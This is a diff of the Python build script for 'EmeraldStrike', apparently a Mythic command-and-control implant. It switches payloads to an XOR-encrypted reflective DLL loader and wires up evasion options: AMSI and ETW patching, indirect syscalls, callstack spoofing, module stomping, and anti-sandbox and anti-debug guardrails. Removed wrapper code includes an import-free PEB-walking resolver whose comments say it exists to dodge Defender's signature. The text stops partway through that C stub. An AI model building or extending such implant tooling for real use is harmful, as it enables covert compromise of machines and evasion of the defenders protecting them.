@@ -1,13 +1,12 @@
 import pathlib
 import os
-import re
-import struct
+import sys
+import json
 import shutil
 import tempfile
 import asyncio
 import zipfile
 import logging
-import json
 import io
 import secrets
 import base64 as b64mod
@@ -18,6 +17,12 @@ from mythic_container.MythicCommandBase import *
 from mythic_container.MythicRPC import *
 
 logger = logging.getLogger("emeraldstrike.builder")
+
+# Shared config renderer + RDI assembler (agent_code/esbuild.py) - single
+# source of truth for config stamping; the same module backs the standalone
+# build.py CLI. Imports cleanly without mythic_container.
+sys.path.insert(0, str(pathlib.Path(__file__).resolve().parent.parent / "agent_code"))
+import esbuild
 
 
 async def _run_with_timeout(proc, timeout, label):
@@ -48,6 +53,7 @@ class EmeraldStrike(PayloadType):
     c2_profiles = ["http", "smb", "azure_blob"]
     mythic_encrypts = True
     translation_container = "EmeraldStrikeTranslator"
+    semver = "2.3.0"
 
     agent_path = pathlib.Path(__file__).resolve().parent.parent
     agent_icon_path = agent_path / "assets" / "emeraldstrike_logo.png"
@@ -89,9 +95,9 @@ class EmeraldStrike(PayloadType):
             name="loader_type",
             group_name="UDRL",
             parameter_type=BuildParameterType.ChooseOne,
-            choices=["default", "udrl-vs"],
-            default_value="default",
-            description="Loader type: default (raw PIC) or udrl-vs (User Defined Reflective Loader kit)",
+            choices=["reflective", "udrl-vs"],
+            default_value="reflective",
+            description="Loader type: reflective (default; RDI stage-0 bootstrap + XOR-encrypted agent DLL) or udrl-vs (User Defined Reflective Loader kit)",
         ),
         BuildParameter(
             name="udrl_vs_file",
@@ -272,6 +278,18 @@ class EmeraldStrike(PayloadType):
                 HideCondition(name="module_shift", operand=HideConditionOperand.NotEQ, value="True"),
             ],
         ),
+        BuildParameter(
+            name="shift_bootstrap",
+            group_name="Evasion",
+            parameter_type=BuildParameterType.Boolean,
+            default_value=False,
+            description="Shift-and-restore bootstrap (x64 only): run execute-assembly/BOF bootstraps inside a shifted DLL section in-process and restore the original bytes afterwards - zero residual artifacts, no sacrifice process.",
+            hide_conditions=[
+                HideCondition(name="architecture", operand=HideConditionOperand.NotEQ, value="x64"),
+                HideCondition(name="loader_type", operand=HideConditionOperand.EQ, value="udrl-vs"),
+                HideCondition(name="module_shift", operand=HideConditionOperand.EQ, value=False),
+            ],
+        ),
         # ── Guardrails ──
         BuildParameter(
             name="guardrail_pre_sleep",
@@ -322,18 +340,6 @@ class EmeraldStrike(PayloadType):
             default_value=False,
             description="Anti-emulation: timing, 1M failed CloseHandle, env consistency, NUMA alloc, 100M CPU burn, 256MB large alloc",
         ),
-        BuildParameter(
-            name="shift_bootstrap",
-            group_name="Evasion",
-            parameter_type=BuildParameterType.Boolean,
-            default_value=False,
-            description="Shift-and-restore bootstrap (x64 only): run execute-assembly/BOF bootstraps inside a shifted DLL section in-process and restore the original bytes afterwards - zero residual artifacts, no sacrifice process.",
-            hide_conditions=[
-                HideCondition(name="architecture", operand=HideConditionOperand.NotEQ, value="x64"),
-                HideCondition(name="loader_type", operand=HideConditionOperand.EQ, value="udrl-vs"),
-                HideCondition(name="module_shift", operand=HideConditionOperand.EQ, value=False),
-            ],
-        ),
     ]
 
     build_steps = [
@@ -371,14 +377,8 @@ class EmeraldStrike(PayloadType):
                 c2_params = c2.get_parameters_dict()
                 break
 
-            transport_define = ""
             blob_provision = None
-            if c2_profile_name == "http":
-                transport_define = "#define HTTP_TRANSPORT"
-            elif c2_profile_name == "smb":
-                transport_define = "#define SMB_TRANSPORT"
-            elif c2_profile_name == "azure_blob":
-                transport_define = "#define AZURE_BLOB_TRANSPORT"
+            if c2_profile_name == "azure_blob":
                 # Provision the per-payload container + SAS via the C2 profile's
                 # generate_config RPC. The account key never leaves the server;
                 # only the endpoint/container/SAS are stamped into the agent.
@@ -395,16 +395,11 @@ class EmeraldStrike(PayloadType):
                     StepSuccess=True,
                 ))
 
-            config_bytes = self._serialize_config(c2_profile_name, c2_params, blob_provision)
-            config_hex = ", ".join(f"0x{b:02x}" for b in config_bytes)
-
-            # Stamp config.h
             config_h_path = os.path.join(dst_path, "include", "config.h")
-            with open(config_h_path, "r") as f:
-                config_content = f.read()
 
             selected_cmds = {c.lower() for c in self.commands.get_commands()}
-            # Commands replaced by BOF redirects via inline_execute.
+
+            # Commands replaced by BOF redirects via inline_execute (c5bb5c3).
             # Their C++ implementations are still on disk but must not be
             # compiled in -- the Mythic-side .py files now load a .o BOF
             # and redirect the task to inline_execute at tasking time.
@@ -414,25 +409,20 @@ class EmeraldStrike(PayloadType):
                 "uptime", "windowlist",
             }
             selected_cmds -= _BOF_REPLACED
-            all_cmd_macros = re.findall(r'#define (INCLUDE_CMD_\w+)', config_content)
-            cmd_defines = []
-            for macro in all_cmd_macros:
-                name = macro.replace("INCLUDE_CMD_", "").lower()
-                if name in selected_cmds:
-                    cmd_defines.append(f"#define {macro}")
-                else:
-                    cmd_defines.append(f"// #undef {macro}")
-            cmd_defines_str = "\n".join(cmd_defines)
-
-            evasion_defines = self._build_evasion_defines()
 
             # Determine build mode early; UDRL needs mask built before config stamp
             try:
                 loader_type = self.get_parameter("loader_type")
             except Exception:
-                loader_type = "default"
+                loader_type = "reflective"
 
             is_udrl = loader_type == "udrl-vs"
+
+            if loader_type == "reflective" and arch != "x64":
+                raise Exception(
+                    "The reflective RDI loader requires the x64 architecture "
+                    "(the stage-0 entry is win64 nasm)"
+                )
 
             # Build sleepmask COFF if UDRL mode. Must happen before config stamp.
             sleepmask_coff_define = ""
@@ -474,13 +464,14 @@ class EmeraldStrike(PayloadType):
             else:
                 logger.info("BOF bootstrap not built; fork-and-run inline_execute disabled")
 
-            config_content = config_content.replace("%TRANSPORT_DEFINE%", transport_define)
-            config_content = config_content.replace("%CONFIG_BYTES%", config_hex)
-            config_content = config_content.replace("%COMMAND_DEFINES%", cmd_defines_str)
-            config_content = config_content.replace("%EVASION_DEFINES%", evasion_defines)
-            config_content = config_content.replace("%SLEEPMASK_COFF_DEFINE%", sleepmask_coff_define)
-            config_content = config_content.replace("%CLR_BOOTSTRAP_DEFINE%", clr_bootstrap_define)
-            config_content = config_content.replace("%BOF_BOOTSTRAP_DEFINE%", bof_bootstrap_define)
+            # Render the stamped config.h through the shared renderer
+            # (agent_code/esbuild.py + templates/config.h.j2) — same
+            # jinja2+pydantic pipeline as the standalone build.py CLI.
+            cfg = self._esbuild_config(
+                c2_profile_name, c2_params, blob_provision, selected_cmds, loader_type,
+                sleepmask_coff_define, clr_bootstrap_define, bof_bootstrap_define,
+            )
+            config_content = esbuild.render_config(cfg)
 
             with open(config_h_path, "w") as f:
                 f.write(config_content)
@@ -493,14 +484,10 @@ class EmeraldStrike(PayloadType):
                            + (f", sleepmask COFF {len(mask_coff_bytes)} bytes" if is_udrl and mask_coff_bytes else ""),
                 StepSuccess=True,
             ))
-            is_dll = output_type == "dll"
-
-            if is_udrl or is_dll:
-                make_target = f"dll-{arch}"
-            elif debug:
-                make_target = f"{arch}-debug"
-            else:
-                make_target = arch
+            # Both loader types compile the agent as a DLL: reflective embeds
+            # it XOR-encrypted behind the RDI stage-0 bootstrap; udrl-vs links
+            # it after the kit loader.
+            make_target = f"dll-{arch}"
 
             # ── Per-build randomisation ──
             # Every payload gets a fresh string-cipher keystream (OBF_XK/XM)
@@ -585,46 +572,50 @@ class EmeraldStrike(PayloadType):
                     resp.payload = udrl_result
                     resp.build_message = f"EmeraldStrike {arch} UDRL-VS shellcode: {len(udrl_result)} bytes"
 
-            elif is_dll:
-                # DLL mode: return the compiled PE DLL directly
+            else:
+                # Reflective mode (default): read the compiled DLL, build the
+                # RDI stage-0 bootstrap and assemble
+                # `bootstrap || descriptor || xor(dll)` via esbuild.
                 dll_path = os.path.join(dst_path, "bin", f"emeraldstrike.{arch}.dll")
                 with open(dll_path, "rb") as f:
                     dll_bytes = f.read()
-                resp.payload = dll_bytes
-                resp.build_message = f"EmeraldStrike {arch} dll: {len(dll_bytes)} bytes"
 
-            else:
-                # PIC mode: read the extracted .text shellcode
-                bin_path = os.path.join(dst_path, "bin", f"emeraldstrike.{arch}.bin")
-                with open(bin_path, "rb") as f:
-                    shellcode = f.read()
+                bootstrap = await self._build_rdi_bootstrap(arch, dst_path)
+                if bootstrap is None:
+                    resp.status = BuildStatus.Error
+                    resp.build_message = "RDI bootstrap build failed"
+                    await SendMythicRPCPayloadUpdatebuildStep(MythicRPCPayloadUpdateBuildStepMessage(
+                        PayloadUUID=self.uuid,
+                        StepName="Wrapping",
+                        StepStdout="RDI bootstrap build failed",
+                        StepSuccess=False,
+                    ))
+                    return resp
 
-                # x86 has no RIP-relative addressing, so the compiler baked in
-                # absolute addresses resolved against VMA 0. Whoever loads the
-                # shellcode must bias them by the load address. Compute the list
-                # of offsets that need it (x64 needs none - RIP-relative).
-                reloc_offsets = None
-                if arch == "x86":
-                    probe_path = os.path.join(dst_path, "bin", f"emeraldstrike.x86.probe.bin")
-                    reloc_offsets = self._x86_reloc_offsets(bin_path, probe_path)
+                rdi_blob = esbuild.assemble_rdi(bootstrap, dll_bytes)
+                logger.info(
+                    f"RDI blob assembled: {len(bootstrap)} bootstrap + "
+                    f"{esbuild.RDI_DESCRIPTOR_SIZE} descriptor + {len(dll_bytes)} "
+                    f"XOR'd DLL = {len(rdi_blob)} bytes"
+                )
 
-                if output_type == "bin":
-                    resp.payload = shellcode
-                    resp.build_message = f"EmeraldStrike {arch} PIC shellcode: {len(shellcode)} bytes"
-                else:
-                    wrapped = await self._wrap_in_pe(shellcode, output_type, arch, agent_build_path, debug, reloc_offsets)
+                if output_type in ("exe", "dll"):
+                    wrapped = await self._wrap_in_pe(rdi_blob, output_type, arch, agent_build_path, debug)
                     if wrapped is None:
                         resp.status = BuildStatus.Error
-                        resp.build_message = "PE wrapping failed"
+                        resp.build_message = "RDI PE wrapping failed"
                         await SendMythicRPCPayloadUpdatebuildStep(MythicRPCPayloadUpdateBuildStepMessage(
                             PayloadUUID=self.uuid,
                             StepName="Wrapping",
-                            StepStdout="PE wrapping failed",
+                            StepStdout="RDI PE wrapping failed",
                             StepSuccess=False,
                         ))
                         return resp
                     resp.payload = wrapped
-                    resp.build_message = f"EmeraldStrike {arch} {output_type}: {len(wrapped)} bytes"
+                    resp.build_message = f"EmeraldStrike {arch} reflective {output_type}: {len(wrapped)} bytes"
+                else:
+                    resp.payload = rdi_blob
+                    resp.build_message = f"EmeraldStrike {arch} reflective RDI blob: {len(rdi_blob)} bytes"
 
             ext_map = {"bin": "bin", "exe": "exe", "dll": "dll"}
             resp.updated_filename = f"emeraldstrike.{ext_map.get(output_type, 'bin')}"
@@ -643,12 +634,15 @@ class EmeraldStrike(PayloadType):
 
         return resp
 
-    def _serialize_config(self, c2_profile, c2_params, blob_provision=None):
-        buf = b""
+    def _esbuild_config(self, c2_profile, c2_params, blob_provision,
+                        selected_cmds, loader_type,
+                        sleepmask_coff_define, clr_bootstrap_define,
+                        bof_bootstrap_define):
+        """Map the Mythic build params onto the shared esbuild.Config.
 
-        uuid_bytes = self.uuid.encode("utf-8")[:36].ljust(36, b"\x00")
-        buf += uuid_bytes
-
+        Same data sources as the retired %PLACEHOLDER% stamping path: the
+        renderer (esbuild.render_config) produces a byte-identical config.h
+        for identical inputs."""
         aes_key = b"\x00" * 32
         aes_psk = c2_params.get("AESPSK", {})
         if isinstance(aes_psk, dict) and aes_psk.get("enc_key"):
@@ -658,79 +652,88 @@ class EmeraldStrike(PayloadType):
                 aes_key = b64mod.b64decode(aes_psk)[:32].ljust(32, b"\x00")
             except Exception:
                 pass
-        buf += aes_key
 
-        interval = int(c2_params.get("callback_interval", 10)) * 1000
-        buf += struct.pack(">I", interval)
+        def param(name, default):
+            try:
+                value = self.get_parameter(name)
+                return value if value is not None else default
+            except Exception:
+                return default
 
-        jitter = int(c2_params.get("callback_jitter", 23))
-        buf += struct.pack(">I", jitter)
+        headers = c2_params.get("headers", {})
+        if isinstance(headers, str):
+            try:
+                headers = json.loads(headers)
+            except Exception:
+                headers = {}
+        if not isinstance(headers, dict):
+            headers = {}
+        ua = headers.get("User-Agent", c2_params.get("USER_AGENT", "Mozilla/5.0"))
 
-        buf += struct.pack(">I", 0)  # killdate
+        spoof_mode = param("callstack_spoof", "none")
+        if loader_type == "udrl-vs":
+            spoof_mode = "none"
+        module_stomp = param("module_stomp", False)
+        if loader_type == "udrl-vs":
+            module_stomp = False
 
-        # Pre-sleep seconds (guardrails delay before first C2 contact)
-        try:
-            pre_sleep = int(self.get_parameter("pre_sleep_seconds"))
-        except Exception:
-            pre_sleep = 0
-        buf += struct.pack(">I", pre_sleep)
-
-        if c2_profile == "http":
-            host = c2_params.get("callback_host", "")
-            if "://" in host:
-                host = host.split("://", 1)[1]
-            if host.endswith("/"):
-                host = host[:-1]
-            buf += self._pack_string(host)
-
-            port = int(c2_params.get("callback_port", 80))
-            buf += struct.pack(">I", port)
-
-            use_ssl = 1 if "https" in c2_params.get("callback_host", "") else 0
-            buf += struct.pack("B", use_ssl)
-
-            headers = c2_params.get("headers", {})
-            if isinstance(headers, str):
-                import json as _json
-                try:
-                    headers = _json.loads(headers)
-                except Exception:
-                    headers = {}
-            ua = headers.get("User-Agent", c2_params.get("USER_AGENT", "Mozilla/5.0"))
-            buf += self._pack_string(ua)
-
-            get_uri = c2_params.get("get_uri", "index")
-            post_uri = c2_params.get("post_uri", "data")
-            buf += self._pack_string(get_uri)
-            buf += self._pack_string(post_uri)
-
-            query_param = c2_params.get("query_path_name", "q")
-            buf += self._pack_string(query_param)
-
-            proxy_host = c2_params.get("proxy_host", "")
-            if proxy_host:
-                buf += struct.pack("B", 1)
-                buf += self._pack_string(proxy_host)
-                buf += struct.pack(">I", int(c2_params.get("proxy_port", 8080)))
-                buf += self._pack_string(c2_params.get("proxy_user", ""))
-                buf += self._pack_string(c2_params.get("proxy_pass", ""))
-            else:
-                buf += struct.pack("B", 0)
-
-        elif c2_profile == "smb":
-            pipename = c2_params.get("pipename", "")
-            buf += self._pack_string(pipename)
-
-        elif c2_profile == "azure_blob":
-            if not blob_provision:
-                raise Exception("azure_blob profile selected but container provisioning did not run")
-            # Mirrors the AZURE_BLOB_TRANSPORT branch of parse_config exactly:
-            # host, container, sas - all length-prefixed strings.
-            buf += self._pack_string(blob_provision["host"])
-            buf += self._pack_string(blob_provision["container_name"])
-            buf += self._pack_string(blob_provision["sas_token"])
-
-        return buf
+        return esbuild.Config(
+            uuid=self.uuid,
+            aes_key=aes_key,
+            transport=c2_profile,
+            host=c2_params.get("callback_host", ""),
+            port=int(c2_params.get("callback_port", 80)),
+            use_ssl="https" in c2_params.get("callback_host", ""),
+            headers=[ua] if ua else [],
+            get_uri=c2_params.get("get_uri", "index"),
+            post_uri=c2_params.get("post_uri", "data"),
+            query_param=c2_params.get("query_path_name", "q"),
+            proxy_host=c2_params.get("proxy_host", ""),
+            proxy_port=int(c2_params.get("proxy_port", 8080)),
+            proxy_user=c2_params.get("proxy_user", ""),
+            proxy_pass=c2_params.get("proxy_pass", ""),
+            smb_pipename=c2_params.get("pipename", ""),
+            azure_endpoint=blob_provision["host"] if blob_provision else "",
+            azure_container=blob_provision["container_name"] if blob_provision else "",
+            azure_sas=blob_provision["sas_token"] if blob_provision else "",
+            interval_s=int(c2_params.get("callback_interval", 10)),
+            jitter_pct=int(c2_params.get("callback_jitter", 23)),
+            pre_sleep=(lambda v: int(v) if str(v).isdigit() else 0)(param("pre_sleep_seconds", "0")),
+            commands=[c for c in selected_cmds],
+            injection_technique=param("injection_technique", "crt"),
+            sleep_mask=param("sleep_mask", "default"),
+            evasion=esbuild.EvasionFlags(
+                amsi=param("patch_amsi", True),
+                etw=param("patch_etw", True),
+                cleanup=param("cleanup", True),
+                hellshall=param("indirect_syscalls", True),
+                indirect_syscalls=param("indirect_syscalls", True),
+                callstack_spoof=(spoof_mode != "none"),
+                module_stomp=module_stomp,
+                module_overload=param("module_overload", False),
+                module_shift=param("module_shift", False),
+                beacon_gate=param("beacon_gate", True),
+                stomppe=param("stomppe", True),
+                obfuscate=param("obfuscate", False),
+                userwx=param("userwx", False),
+                smartinject=param("smartinject", True),
+                hash_resolution=param("hash_resolution", "dynamic"),
+                http_library=param("http_library", "wininet"),
+                spoof_mode=spoof_mode,
+                spoof_module=param("callstack_spoof_module", ""),
+                guardrail_pre_sleep=param("guardrail_pre_sleep", False),
+                guardrail_computational_delay=param("guardrail_computational_delay", False),
+                guardrail_anti_debug=param("guardrail_anti_debug", False),
+                guardrail_domain_joined=param("guardrail_domain_joined", False),
+                guardrail_anti_sandbox=param("guardrail_anti_sandbox", False),
+                guardrail_anti_emulation=param("guardrail_anti_emulation", False),
+            ),
+            debug=param("debug", False),
+            loader_type=loader_type,
+            sleepmask_coff_define=sleepmask_coff_define,
+            clr_bootstrap_define=clr_bootstrap_define,
+            bof_bootstrap_define=bof_bootstrap_define,
+        )
 
     async def _provision_azure_blob(self, c2_params: dict) -> dict:
         """Ask the azure_blob C2 profile to create this payload's container and
@@ -769,486 +772,19 @@ class EmeraldStrike(PayloadType):
             "sas_token": res["sas_token"].lstrip("?"),
         }
 
-    def _pack_string(self, s):
-        if isinstance(s, str):
-            s = s.encode("utf-8")
-        return struct.pack(">I", len(s)) + s
+    async def _wrap_in_pe(self, shellcode, output_type, arch, build_path, debug=False):
+        """Wrap shellcode (RDI blob or UDRL kit output) in a zero-RWX PE.
 
-    def _build_evasion_defines(self):
-        defines = []
+        The wrapper stub source comes from esbuild.build_wrapper_c: RW
+        allocation -> memcpy_ -> XOR decrypt -> VirtualProtect to
+        PAGE_EXECUTE_READ -> jump. Never RWX - the RDI blob never writes its
+        own pages (agent data lives in the mapped DLL image the bootstrap
+        allocates separately). Per-build randomization (XOR key, layout pad)
+        and the djb2-hashed import-free resolver live in the shared
+        generator; the UDRL kit stays completely untouched - any
+        template-compatible kit works without modification."""
+        loader_code = esbuild.build_wrapper_c(shellcode, output_type)
 
-        try:
-            mask_type = self.get_parameter("sleep_mask")
-        except Exception:
-            mask_type = "default"
-
-        try:
-            loader_type = self.get_parameter("loader_type")
-        except Exception:
-            loader_type = "default"
-
-        if loader_type == "udrl-vs":
-            mask_type = "udrl"
-
-        mask_map = {
-            "none": "MASK_NONE",
-            "default": "MASK_DEFAULT",
-            "ekko": "MASK_EKKO",
-            "udrl": "MASK_UDRL",
-        }
-        defines.append(f"#define SLEEP_MASK_TYPE {mask_map.get(mask_type, 'MASK_DEFAULT')}")
-
-        try:
-            inject = self.get_parameter("injection_technique")
-        except Exception:
-            inject = "crt"
-        inject_map = {"crt": "INJECT_CRT", "apc": "INJECT_APC", "section": "INJECT_SECTION", "custom": "INJECT_CUSTOM", "cascade": "INJECT_CASCADE"}
-        defines.append(f"#define INJECTION_TECHNIQUE {inject_map.get(inject, 'INJECT_CRT')}")
-
-        try:
-            cleanup = self.get_parameter("cleanup")
-        except Exception:
-            cleanup = True
-        if cleanup and loader_type != "udrl-vs":
-            defines.append("#define INCLUDE_EVASION_CLEANUP")
-
-        try:
-            stomppe = self.get_parameter("stomppe")
-        except Exception:
-            stomppe = True
-        if stomppe:
-            defines.append("#define INCLUDE_EVASION_STOMPPE")
-
-        try:
-            obfuscate = self.get_parameter("obfuscate")
-        except Exception:
-            obfuscate = False
-        if obfuscate:
-            defines.append("#define INCLUDE_EVASION_OBFUSCATE")
-
-        try:
-            userwx = self.get_parameter("userwx")
-        except Exception:
-            userwx = False
-        if userwx:
-            defines.append("#define EVASION_USERWX")
-
-        try:
-            smartinject = self.get_parameter("smartinject")
-        except Exception:
-            smartinject = True
-        if smartinject:
-            defines.append("#define INCLUDE_EVASION_SMARTINJECT")
-
-        try:
-            patch_amsi = self.get_parameter("patch_amsi")
-        except Exception:
-            patch_amsi = True
-        if patch_amsi:
-            defines.append("#define INCLUDE_EVASION_AMSI")
-
-        try:
-            patch_etw = self.get_parameter("patch_etw")
-        except Exception:
-            patch_etw = True
-        if patch_etw:
-            defines.append("#define INCLUDE_EVASION_ETW")
-
-        try:
-            beacon_gate = self.get_parameter("beacon_gate")
-        except Exception:
-            beacon_gate = True
-        if beacon_gate:
-            defines.append("#define BEACON_GATE_ENABLED 1")
-
-        try:
-            indirect_syscalls = self.get_parameter("indirect_syscalls")
-        except Exception:
-            indirect_syscalls = True
-        if indirect_syscalls:
-            defines.append("#define INCLUDE_EVASION_HELLSHALL")
-            try:
-                hash_res = self.get_parameter("hash_resolution")
-            except Exception:
-                hash_res = "dynamic"
-            if hash_res == "dynamic":
-                defines.append("#define HH_HASH_DYNAMIC")
-
-        try:
-            http_lib = self.get_parameter("http_library")
-        except Exception:
-            http_lib = "wininet"
-        if http_lib == "wininet":
-            defines.append("#define USE_WININET")
-        else:
-            defines.append("#define USE_WINHTTP")
-
-        # Callstack spoofing (x64 only - desync/SilentMoonwalk)
-        # Not available under UDRL: the desync ROP stub assumes the standalone
-        # PIC entry path, so force-none regardless of any stale UI value.
-        try:
-            loader_type = self.get_parameter("loader_type")
-        except Exception:
-            loader_type = "default"
-        try:
-            cs_spoof = self.get_parameter("callstack_spoof")
-        except Exception:
-            cs_spoof = "none"
-        if loader_type == "udrl-vs":
-            cs_spoof = "none"
-        spoof_map = {"none": "SPOOF_NONE", "wmi": "SPOOF_WMI", "rpc": "SPOOF_RPC", "custom": "SPOOF_CUSTOM"}
-        spoof_mode = spoof_map.get(cs_spoof, "SPOOF_NONE")
-        defines.append(f"#define CALLSTACK_SPOOF_MODE {spoof_mode}")
-        if cs_spoof != "none":
-            defines.append("#define INCLUDE_EVASION_CALLSTACK_SPOOF")
-            if cs_spoof == "custom":
-                try:
-                    cs_module = self.get_parameter("callstack_spoof_module")
-                except Exception:
-                    cs_module = ""
-                if cs_module:
-                    defines.append(f'#define CALLSTACK_SPOOF_CUSTOM_MODULE "{cs_module}"')
-
-        # Module stomping (x64 only) - disabled under UDRL along with spoofing
-        try:
-            module_stomp = self.get_parameter("module_stomp")
-        except Exception:
-            module_stomp = False
-        if loader_type == "udrl-vs":
-            module_stomp = False
-        if module_stomp:
-            defines.append("#define INCLUDE_EVASION_MODULE_STOMP")
-            # Module overloading (raw NtCreateSection SEC_IMAGE mapping, no loader /
-            # VEH / debug registers). Opt-in: the overload path is newer and less
-            # battle-tested than the VEH stomp (WsmSvc sacrifice crashes, fallback
-            # null-call - documented in the skill reference).
-            try:
-                overload = self.get_parameter("module_overload")
-            except Exception:
-                overload = False
-            if overload:
-                defines.append("#define MODULE_STOMP_OVERLOAD 1")
-
-        # Module shifting REMOVED (2026-11-08): the shift path re-enters the
-        # loader via LoadLibraryExW while the first stomp's hardware debug
-        # registers are still live, causing an unhandled #DB at the
-        # RtlImageNtHeaderEx slot. It needs its own DR lifecycle rework before
-        # it can come back. Parameters are accepted for payload-definition
-        # compatibility but never emit defines.
-        try:
-            self.get_parameter("module_shift")
-        except Exception:
-            pass
-        try:
-            self.get_parameter("shift_bootstrap")
-        except Exception:
-            pass
-
-        # ── Guardrails ──
-        guardrail_map = {
-            "guardrail_pre_sleep": "INCLUDE_GUARDRAIL_PRE_SLEEP",
-            "guardrail_computational_delay": "INCLUDE_GUARDRAIL_COMPUTATIONAL_DELAY",
-            "guardrail_anti_debug": "INCLUDE_GUARDRAIL_ANTI_DEBUG",
-            "guardrail_domain_joined": "INCLUDE_GUARDRAIL_DOMAIN_JOINED",
-            "guardrail_anti_sandbox": "INCLUDE_GUARDRAIL_ANTI_SANDBOX",
-            "guardrail_anti_emulation": "INCLUDE_GUARDRAIL_ANTI_EMULATION",
-        }
-        for param_name, macro in guardrail_map.items():
-            try:
-                val = self.get_parameter(param_name)
-            except Exception:
-                val = False
-            if val:
-                defines.append(f"#define {macro}")
-
-        return "\n".join(defines)
-
-    def _x86_reloc_offsets(self, shellcode_path, probe_path):
-        """Locate the dwords in the x86 shellcode that hold absolute addresses.
-
-        i686 has no RIP-relative addressing, so clang emits absolute references
-        for static data. The objects are linked at VMA 0, which resolves those
-        references to bare offsets; the loader copies the shellcode to a random
-        base and must add that base back to each one.
-
-        The linker discards the relocation records for a VMA-0 blob, so the list
-        is recovered by linking the same objects a second time at a different
-        VMA (linker_probe.ld) and diffing the two .text images. Every aligned
-        dword that differs by exactly the VMA delta is an absolute address.
-
-        Returns a sorted list of byte offsets, or None if the probe is missing
-        or the two images disagree in a way that is not a pure VMA shift.
-        """
-        try:
-            with open(shellcode_path, "rb") as f:
-                sc = f.read()
-            with open(probe_path, "rb") as f:
-                probe = f.read()
-        except OSError as e:
-            logger.warning(f"x86 relocation probe unavailable: {e}")
-            return None
-
-        if len(sc) != len(probe):
-            logger.warning(
-                f"x86 relocation probe size mismatch ({len(sc)} vs {len(probe)}); "
-                "skipping relocations"
-            )
-            return None
-
-        VMA_DELTA = 0x10000  # matches linker_probe.ld
-        offsets = []
-        # Scan at every byte offset, not just 4-byte boundaries: an absolute
-        # address can sit mid-instruction (e.g. the disp32 of a lea/mov), and a
-        # boundary-aligned scan misses those and corrupts the fixup list.
-        for i in range(0, len(sc) - 3):
-            a = int.from_bytes(sc[i:i + 4], "little")
-            b = int.from_bytes(probe[i:i + 4], "little")
-            if a != b and (b - a) & 0xFFFFFFFF == VMA_DELTA:
-                offsets.append(i)
-
-        # Self-check: replaying the bias over the base image must reproduce the
-        # probe image exactly. If it does not, the list is incomplete and the
-        # payload would fault on the first absolute reference - fail loudly
-        # rather than ship a broken agent.
-        replay = bytearray(sc)
-        for o in offsets:
-            v = int.from_bytes(replay[o:o + 4], "little")
-            replay[o:o + 4] = ((v + VMA_DELTA) & 0xFFFFFFFF).to_bytes(4, "little")
-        if bytes(replay) != probe:
-            logger.error(
-                "x86 relocation list failed self-check (base+delta does not "
-                "reproduce the probe image); refusing to relocate"
-            )
-            return None
-
-        logger.info(f"x86 shellcode: {len(offsets)} absolute addresses to relocate")
-        return offsets
-
-    async def _wrap_in_pe(self, shellcode, output_type, arch, build_path, debug=False,
-                          reloc_offsets=None):
-        # XOR the shellcode for on-disk obfuscation. The wrapper stub
-        # decrypts after memcpy_ into the RW allocation, before flipping
-        # to RWX and jumping. This keeps the UDRL kit completely untouched
-        # — any template-compatible kit works without modification.
-        XOR_KEY = secrets.randbelow(254) + 1  # 1..254, nonzero, per-build random
-        sc_xored = bytes(b ^ XOR_KEY for b in shellcode)
-        sc_array = ", ".join(f"0x{b:02x}" for b in sc_xored)
-
-        # x86 relocation table: applied by the loader stub after copying the
-        # shellcode, because the compiler's absolute addresses are VMA-0 relative.
-        offsets = reloc_offsets or []
-        off_array = ", ".join(str(o) for o in offsets) if offsets else "0"
-        reloc_code = f"""
-// Absolute-address bias table. Empty (count 0) on x64, which uses RIP-relative
-// addressing and needs no relocation.
-static const unsigned int reloc_offsets[] = {{ {off_array} }};
-#define RELOC_COUNT {len(offsets)}u
-
-static void apply_relocations(unsigned char* base) {{
-    for (unsigned int i = 0; i < RELOC_COUNT; i++) {{
-        *(unsigned int*)(base + reloc_offsets[i]) += (unsigned int)(ULONG_PTR_)base;
-    }}
-}}
-"""
-
-        try:
-            userwx = self.get_parameter("userwx")
-        except Exception:
-            userwx = False
-        # The agent's PIC entry keeps its INSTANCE struct (__Instance/__InstanceStorage,
-        # 16KB) inside .text and writes to it at runtime, so the shellcode region must
-        # be writable. PAGE_EXECUTE_READ faults on the first instance write (AV at the
-        # `mov [__Instance], rcx` in _start). Always allocate RWX in the PIC wrapper.
-        exec_prot = "0x40"  # PAGE_EXECUTE_READWRITE (no windows.h under -nostdlib)
-
-        # Per-build wrapper pad: random-length random bytes shift the PE
-        # layout and break byte-identity between wrapped exes of the same
-        # shellcode - generic signatures can't key on a stable offset.
-        pad_len = 512 + secrets.randbelow(4096)
-        pad_bytes = secrets.token_bytes(pad_len)
-        pad_array = ", ".join(f"0x{b:02x}" for b in pad_bytes)
-
-        # Export-name hashes for the import-free resolver (djb2, key 5381).
-        # Computed here so the wrapper ships no import table at all: a tiny PE
-        # whose only imports are KERNEL32!VirtualAlloc/VirtualProtect is the
-        # textbook shellcode-loader shape Defender's generic signature keys on
-        # (ThreatCheck: bad bytes ended exactly on the IAT strings).
-        def _djb2(s: bytes, key: int = 5381) -> int:
-            h = key
-            for c in s:
-                h = ((h * 33) + c) & 0xFFFFFFFF
-            return h
-
-        h_k32 = _djb2(b"kernel32.dll")
-        h_alloc = _djb2(b"VirtualAlloc")
-        h_protect = _djb2(b"VirtualProtect")
-
-        import_free_prologue = f"""
-// ── Import-free resolver (no IAT, no CRT) ──────────────────────────────────
-// Everything is found by walking the loader's own structures: PEB -> Ldr ->
-// InMemoryOrder module list -> kernel32 -> export directory. Names are
-// compared by hash, so the wrapper contains no import names and no strings.
-typedef unsigned long long u64_;
-typedef unsigned int u32_;
-typedef unsigned short u16_;
-typedef unsigned char u8_;
-typedef int i32_;
-typedef unsigned long long ULONG_PTR_;
-typedef void* pv_;
-
-#define H_KERNEL32  0x{h_k32:08x}u
-#define H_ALLOC     0x{h_alloc:08x}u
-#define H_PROTECT   0x{h_protect:08x}u
-
-static u32_ hsh(const char* s) {{
-    u32_ h = 5381u;
-    while (*s) h = (h * 33u) + (u8_)(*s++);
-    return h;
-}}
-
-static u32_ hsh_w(const u16_* s, u16_ n) {{
-    u32_ h = 5381u;
-    for (u16_ i = 0; i < n; i++) {{
-        u16_ c = s[i];
-        if (c >= 'A' && c <= 'Z') c += 32;          // module names: fold case
-        h = (h * 33u) + (u8_)c;
-    }}
-    return h;
-}}
-
-static pv_ find_export(u64_ base, u32_ want) {{
-    u8_* p = (u8_*)base;
-    u32_ lfanew = *(u32_*)(p + 0x3C);
-    u8_* nt = p + lfanew;
-    u32_ exp_rva = *(u32_*)(nt + 0x88);             // PE32+: DataDirectory[0]
-    if (!exp_rva) return (pv_)0;
-    u8_* e = p + exp_rva;
